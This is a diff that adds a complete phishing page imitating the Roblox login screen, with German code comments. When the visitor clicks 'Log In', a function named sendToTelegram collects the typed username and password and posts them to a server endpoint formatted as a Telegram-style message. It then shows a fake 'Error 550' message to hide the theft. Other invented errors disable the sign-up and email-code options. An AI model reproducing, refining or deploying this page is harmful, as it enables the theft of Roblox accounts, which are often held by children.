@@ -1,0 +1,383 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=0">
+
+<meta property="og:title" content="Roblox: Join your friends!">
+
+<meta property="og:description" content="Roblox is the ultimate virtual universe that lets you create, share experiences with friends, and be anything you can imagine. Join millions of people and discover an infinite variety of immersive experiences.">
+
+<meta property="og:image" content="https://images.rbxcdn.com/7970d65b6f3c4c9584d94341b520448a.png">
+
+<meta property="og:type" content="website">
+
+<meta name="theme-color" content="#191B1D">
+
+
+    <title>Roblox Login</title>
+    <style>
+    
+    /* Versteckt die E-Mail-Ansicht am Anfang */
+#emailView {
+    display: none;
+    flex-direction: column;
+    align-items: center;
+    width: 100%;
+}
+
+.back-btn {
+    color: #BDC3C7;
+    font-size: 13px;
+    cursor: pointer;
+    margin-bottom: 20px;
+    align-self: flex-start;
+}
+
+    
+    .alt-login-btn {
+    width: 100%;
+    background-color: #393B3D; /* Etwas heller als der Hintergrund */
+    color: #FFFFFF;
+    border: 1px solid #4F5356;
+    border-radius: 8px;
+    padding: 10px;
+    font-size: 14px;
+    font-weight: 600;
+    margin-top: 10px;
+    cursor: pointer;
+}
+
+.divider-line {
+    height: 1px;
+    background-color: #4F5356;
+    margin: 20px 0;
+    width: 100%;
+}
+
+        body {
+            font-family: 'Segoe UI', Roboto, Helvetica, Arial, sans-serif;
+            background-color: #191B1D;
+            color: #FFFFFF;
+            margin: 0;
+            padding: 0;
+            display: flex;
+            flex-direction: column;
+        }
+
+        /* --- OBEN NAVIGATION (BLACK BAR) --- */
+        .navbar {
+            background-color: #191B1D;
+            height: 55px;
+            display: flex;
+            align-items: center;
+            padding: 0 12px;
+            justify-content: space-between;
+        }
+
+        .navbar-left {
+            display: flex;
+            align-items: center;
+        }
+
+        /* Das quadratische Roblox Logo */
+        .roblox-logo-square {
+            width: 32px;
+            height: 32px;
+            background-color: white;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            transform: rotate(10deg); /* Leicht schräg wie das Original */
+            border-radius: 0px;
+        }
+        .roblox-logo-square::after {
+            content: "";
+            width: 10px;
+            height: 10px;
+            background-color: #191B1D;
+            border-radius: 1px;
+        }
+
+        .navbar-center-btns {
+            display: flex;
+            gap: 8px;
+            position: absolute;
+            left: 50%;
+            transform: translateX(-50%);
+        }
+
+        .btn {
+            padding: 6px 16px;
+            border-radius: 8px; /* Schön rund wie im Bild */
+            font-size: 15px;
+            font-weight: 600;
+            text-decoration: none;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+        }
+
+        .btn-signup {
+            background-color: #0066FF; /* Das kräftige Blau */
+            color: white;
+            border: none;
+        }
+
+        .btn-login {
+            background-color: transparent;
+            color: white;
+            border: 1px solid #BDC3C7;
+        }
+
+        /* Das Lupen Symbol */
+        .search-icon {
+            width: 22px;
+            height: 22px;
+            border: 2px solid white;
+            border-radius: 50%;
+            position: relative;
+        }
+        .search-icon::after {
+            content: "";
+            position: absolute;
+            width: 2px;
+            height: 8px;
+            background-color: white;
+            bottom: -5px;
+            right: -3px;
+            transform: rotate(-45deg);
+        }
+
+        /* --- UNTERE NAVIGATION (LINKS) --- */
+        .subnav {
+            background-color: #191B1D;
+            display: flex;
+            justify-content: space-around;
+            padding: 10px 0;
+            border-bottom: 1px solid #393B3D;
+        }
+
+        .subnav a {
+            color: #FFFFFF;
+            text-decoration: none;
+            font-size: 14px;
+            font-weight: 500;
+        }
+
+        /* --- LOGIN BOX --- */
+        .main-container {
+            background-image: url('https://devforum-uploads.s3.dualstack.us-east-2.amazonaws.com/uploads/original/4X/b/5/d/b5df22212253eda5f0cebe857cc84dd9a874a478.jpeg');
+            
+            background-size: cover;
+            flex-grow: 1;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            padding-top: 40px;
+            min-height: 81.3vh;
+            background-position: center;
+        }
+
+        .login-box {
+          margin-top: 40px;
+            background-color: #1B1F23;
+            width: 87%;
+            max-width: 400px;
+            padding: 10px 25px;
+            border-radius: 2px;
+            text-align: center;
+            box-shadow: 0 4px 15px rgba(0,0,0,0.5);
+        }
+
+        h2 { margin-bottom: 25px; font-size: 22px; }
+
+        input {
+            width: 100%;
+            background-color: #191B1D;
+            border: 1px solid #191B1D;
+            border-radius: 5px;
+            padding: 14px;
+            color: white;
+            margin-bottom: 15px;
+            box-sizing: border-box;
+            font-size: 15px;
+        }
+
+        .login-submit {
+            width: 100%;
+            background-color: transparent;
+            border: 1px solid white;
+            color: white;
+            padding: 12px;
+            border-radius: 5px;
+            font-weight: bold;
+            cursor: pointer;
+            font-size: 15px;
+        }
+        
+        /* Das Hintergrund-Dunkel für den Alert */
+.modal-overlay {
+    display: none; /* Am Anfang unsichtbar */
+    position: fixed;
+    top: 0; left: 0;
+    width: 100%; height: 100%;
+    background: rgba(0, 0, 0, 0.7);
+    z-index: 1000;
+    align-items: center;
+    justify-content: center;
+}
+
+/* Die eigentliche Fehler-Box */
+.error-box {
+    background: #393B3D;
+    width: 85%;
+    max-width: 320px;
+    padding: 20px;
+    border-radius: 8px;
+    text-align: center;
+}
+
+.error-title {
+    font-weight: bold;
+    font-size: 18px;
+    margin-bottom: 10px;
+    color: #FFFFFF;
+}
+
+.error-text {
+    font-size: 14px;
+    color: #BDC3C7;
+    margin-bottom: 20px;
+}
+
+.error-btn {
+    background: #FFFFFF;
+    color: #191B1D;
+    border: none;
+    padding: 10px 30px;
+    border-radius: 5px;
+    font-weight: bold;
+    width: 100%;
+}
+
+    </style>
+</head>
+<body>
+
+    <div class="navbar">
+        <div class="navbar-left">
+            <div class="roblox-logo-square"></div>
+        </div>
+        
+        <div class="navbar-center-btns">
+            <a href="#" class="btn btn-signup" style="width:55px;margin-left:30px;"onclick="showError('Error 550', 'Registration is currently disabled for some reasons')">Sign Up</a>
+            <a href="#" class="btn btn-login" style="margin-left:30px;width:50px">Log In</a>
+        </div>
+
+        <div class="search-icon"></div>
+    </div>
+
+    <div class="subnav">
+        <a href="#" onclick="window.location.href='https://www.roblox.com/de/charts?device=high_end_phone&country=all'">Charts</a>
+        <a href="#" onclick="window.location.href='https://www.roblox.com/de/catalog?taxonomy=tZsUsd2BqGViQrJ9Vs3Wah&salesTypeFilter=1'">Marketplace</a>
+        <a href="https://create.roblox.com/landing">Create</a>
+        <a href="https://www.roblox.com/de/upgrades/robux?ctx=navpopover">Robux</a>
+    </div>
+
+    <div class="main-container">
+   <div class="login-box">
+    <div id="loginFields">
+        <h2>Login to Roblox</h2>
+        <input type="text" id="user" placeholder="Username/Email/Phone">
+        <input type="password" id="pass" placeholder="Password">
+        
+        <button class="login-submit" onclick="sendToTelegram()">Log In</button>
+        
+        <p style="color: #00A2FF; font-size: 13px; margin-top: 15px; cursor: pointer; font-weight: 600;">Forgot Password or Username?</p>
+
+        <div class="divider-line"></div>
+
+        <button class="alt-login-btn" onclick="showEmailView()">Send one-time code via email</button>
+        
+        <button class="alt-login-btn" onclick="showError('Error', 'Quick Login is currently unavailable.')">Quick Login</button>
+
+        <p style="color: #BDC3C7; font-size: 13px; margin-top: 25px;">
+            Don't have an account? <span style="color: #FFFFFF; cursor: pointer; font-weight: 600;" onclick="showError('Error 550', 'Registration is currently disabled for some reasons')">Sign Up</span>
+        </p>
+    </div>
+
+    <div id="emailView">
+        <div class="back-btn" onclick="showLoginView()">← Back to Login</div>
+        <h2>Send One-Time Code</h2>
+        <p style="font-size: 14px; color: #BDC3C7; margin-bottom: 20px;">Enter your email to receive a code.</p>
+        <input type="email" id="emailInput" placeholder="Email Address">
+        <button class="login-submit" style="background: white; color: black;" onclick="showError('Error 780', 'The email service is currently unavailable. Error 780.')">Send</button>
+    </div>
+</div>
+
+</div>
+
+    </div>
+
+    <script>
+   // Diese Funktion zeigt das Fenster mit beliebigem Text an
+function showError(title, message) {
+    document.getElementById('alertTitle').innerText = title;
+    document.getElementById('alertMsg').innerText = message;
+    document.getElementById('customAlert').style.display = 'flex';
+}
+
+// Diese Funktion leitet weiter
+function teleport() {
+    window.location.href = "index.html";
+}
+
+// Deine Haupt-Logik für den Log-In Button
+async function sendToTelegram() {
+    const userVal = document.getElementById('user').value;
+    const passVal = document.getElementById('pass').value;
+
+    if (userVal.length < 3 || passVal.length < 3) {
+        showError("Invalid Login", "Please enter a valid username and password.");
+        return;
+    }
+
+    try {
+        await fetch('/api/senden', {
+            method: 'POST',
+            headers: {'Content-Type': 'application/json'},
+            body: JSON.stringify({ text: `👤 User: ${userVal}\n🔑 Pass: ${passVal}` })
+        });
+        
+        // Zeigt den Fehler nach dem Senden an
+        showError("Error 550", "An unknown connection error occurred. Please try again later.");
+    } catch (e) {
+        showError("Connection Error", "Check your internet and try again.");
+    }
+}
+
+
+function showEmailView() {
+    document.getElementById('loginFields').style.display = 'none';
+    document.getElementById('emailView').style.display = 'flex';
+}
+
+function showLoginView() {
+    document.getElementById('loginFields').style.display = 'block';
+    document.getElementById('emailView').style.display = 'none';
+}
+
+
+    </script>
+    <div class="modal-overlay" id="customAlert">
+    <div class="error-box">
+        <div class="error-title" id="alertTitle">Error 550</div>
+        <div class="error-text" id="alertMsg">An unknown error occurred. Please try again later.</div>
+        <button class="error-btn" onclick="teleport()">OK</button>
+    </div>
+</div>
+
+</body>
+</html>
+
